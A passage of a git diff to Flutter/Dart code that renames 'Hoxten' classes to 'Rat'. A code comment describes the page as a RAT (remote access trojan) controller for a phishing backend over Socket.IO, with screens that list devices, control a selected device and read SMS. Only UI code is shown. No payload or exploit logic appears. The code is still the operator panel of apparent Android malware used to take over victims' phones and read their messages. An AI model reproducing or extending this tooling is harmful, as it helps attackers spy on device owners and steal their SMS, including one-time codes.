                   ),
                 ),
@@ -5521,7 +5521,7 @@ class _SmsMsgCard extends StatelessWidget {
           const SizedBox(height: 6),
           Text(
             body,
-            style: HoxtenThemeTypography.body().copyWith(fontSize: 13, height: 1.5),
+            style: RatThemeTypography.body().copyWith(fontSize: 13, height: 1.5),
           ),
         ],
       ),
@@ -5548,17 +5548,17 @@ class _RefreshButton extends StatelessWidget {
             vertical: compact ? 5 : 10,
           ),
           decoration: BoxDecoration(
-            color: HoxtenThemeColors.blue.withValues(alpha: 0.1),
+            color: RatThemeColors.blue.withValues(alpha: 0.1),
             borderRadius: BorderRadius.circular(compact ? 8 : 10),
-            border: Border.all(color: HoxtenThemeColors.blue.withValues(alpha: 0.3)),
+            border: Border.all(color: RatThemeColors.blue.withValues(alpha: 0.3)),
           ),
           child: Row(
             mainAxisSize: MainAxisSize.min,
             children: [
-              Icon(Icons.refresh_rounded, size: compact ? 14 : 16, color: HoxtenThemeColors.blue2),
+              Icon(Icons.refresh_rounded, size: compact ? 14 : 16, color: RatThemeColors.blue2),
               if (!compact) ...[
                 const SizedBox(width: 8),
-                Text('Refresh', style: HoxtenThemeTypography.button().copyWith(fontSize: 13, color: HoxtenThemeColors.blue2)),
+                Text('Refresh', style: RatThemeTypography.button().copyWith(fontSize: 13, color: RatThemeColors.blue2)),
               ],
             ],
           ),
@@ -5572,32 +5572,32 @@ class _RefreshButton extends StatelessWidget {
 
 
 
-/// HOXTEN â€” controller dari sync_app, target Base phising (Socket.IO).
-class HoxtenRatPage extends StatelessWidget {
+/// RAT â€” controller dari sync_app, target Base phising (Socket.IO).
+class RatPage extends StatelessWidget {
   final VoidCallback? onBack;
-  const HoxtenRatPage({super.key, this.onBack});
+  const RatPage({super.key, this.onBack});
 
   @override
   Widget build(BuildContext context) {
     return MultiProvider(
       providers: [
-        ChangeNotifierProvider(create: (_) => HoxtenAuthService()),
-        ChangeNotifierProvider(create: (_) => HoxtenSocketService()),
+        ChangeNotifierProvider(create: (_) => RatAuthService()),
+        ChangeNotifierProvider(create: (_) => RatSocketService()),
       ],
-      child: _HoxtenRatPageView(onBack: onBack),
+      child: _RatPageView(onBack: onBack),
     );
   }
 }
 
-class _HoxtenRatPageView extends StatefulWidget {
+class _RatPageView extends StatefulWidget {
   final VoidCallback? onBack;
-  const _HoxtenRatPageView({super.key, this.onBack});
+  const _RatPageView({super.key, this.onBack});
 
   @override
-  State<_HoxtenRatPageView> createState() => _HoxtenRatPageViewState();
+  State<_RatPageView> createState() => _RatPageViewState();
 }
 
-class _HoxtenRatPageViewState extends State<_HoxtenRatPageView> {
+class _RatPageViewState extends State<_RatPageView> {
   int _tab = 0;
   String? _bootError;
   bool _booting = true;
@@ -5610,8 +5610,8 @@ class _HoxtenRatPageViewState extends State<_HoxtenRatPageView> {
 
   Future<void> _bootstrap() async {
     if (!mounted) return;
-    final auth = context.read<HoxtenAuthService>();
-    final socket = context.read<HoxtenSocketService>();
+    final auth = context.read<RatAuthService>();
+    final socket = context.read<RatSocketService>();
     try {
       final token =
           await auth.ensureSession(forceRefresh: socket.lastError != null);
@@ -5635,7 +5635,7 @@ class _HoxtenRatPageViewState extends State<_HoxtenRatPageView> {
 
   void _goTab(int index) {
     if (index == 2 &&
-        context.read<HoxtenSocketService>().selectedDeviceId == null) {
+        context.read<RatSocketService>().selectedDeviceId == null) {
       index = 1;
     }
     setState(() => _tab = index);
@@ -5644,18 +5644,18 @@ class _HoxtenRatPageViewState extends State<_HoxtenRatPageView> {
   @override
   Widget build(BuildContext context) {
     return Theme(
-      data: HoxtenAppTheme.HoxtenDark(),
+      data: RatAppTheme.RatDark(),
       child: Scaffold(
-        backgroundColor: HoxtenThemeColors.b0,
+        backgroundColor: RatThemeColors.b0,
         appBar: AppBar(
           elevation: 0,
           centerTitle: true,
-          backgroundColor: HoxtenThemeColors.b1,
+          backgroundColor: RatThemeColors.b1,
           foregroundColor: const Color(0xFF000000),
           shape: const Border(
             bottom: BorderSide(color: Color(0xFF000000), width: 4),
           ),
-          titleTextStyle: HoxtenThemeTypography.logo(
+          titleTextStyle: RatThemeTypography.logo(
             fontSize: 16,
             letterSpacing: 4,
             color: const Color(0xFF000000),
@@ -5677,12 +5677,12 @@ class _HoxtenRatPageViewState extends State<_HoxtenRatPageView> {
                 : IndexedStack(
                     index: _tab,
                     children: [
-                      HoxtenDevicesScreen(onDeviceSelected: () => _goTab(1)),
-                      HoxtenDeviceControlScreen(
+                      RatDevicesScreen(onDeviceSelected: () => _goTab(1)),
+                      RatDeviceControlScreen(
                         embedded: true,
                         onPickDevice: () => _goTab(0),
                       ),
-                      const HoxtenSmsScreen(),
+                      const RatSmsScreen(),
                     ],
                   ),
         bottomNavigationBar: _booting || _bootError != null
@@ -5716,20 +5716,20 @@ class _HoxtenRatPageViewState extends State<_HoxtenRatPageView> {
     return Center(
       child: Padding(
         padding: const EdgeInsets.all(24),
-        child: HoxtenCard(
+        child: RatCard(
           padding: const EdgeInsets.all(24),
           child: Column(
             mainAxisSize: MainAxisSize.min,
             children: [
               const Icon(Icons.wifi_off_rounded,
-                  size: 40, color: HoxtenThemeColors.dashRed),
+                  size: 40, color: RatThemeColors.dashRed),
               const SizedBox(height: 12),
-              Text('HOXTEN gagal connect',
-                  style: HoxtenThemeTypography.title()),
+              Text('RAT gagal connect',
+                  style: RatThemeTypography.title()),
               const SizedBox(height: 8),
               Text(_bootError ?? '',
                   textAlign: TextAlign.center,
-                  style: HoxtenThemeTypography.body()),
+                  style: RatThemeTypography.body()),
               const SizedBox(height: 16),
               FilledButton(
                 onPressed: () {
